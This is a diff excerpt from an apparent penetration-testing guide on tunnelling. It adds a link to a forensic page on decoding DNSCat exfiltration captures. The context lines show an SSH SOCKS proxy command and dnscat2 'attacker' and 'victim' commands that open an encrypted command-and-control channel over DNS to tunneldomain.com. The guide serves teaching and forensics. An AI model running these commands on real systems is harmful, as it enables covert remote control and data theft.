@@ -676,6 +676,8 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 Dnscat2 establishes an encrypted command-and-control channel through DNS; the server and client commands below follow its documented usage.<sup>[[32]](#references)</sup>
 
+If instead you have a capture of **unencrypted DNSCat exfiltration**, see [DNSCat PCAP decoding and stream recovery](../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/dnscat-exfiltration.md). That forensic workflow has different prerequisites from setting up an encrypted tunnel.
+
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
 victim> ./dnscat2 tunneldomain.com
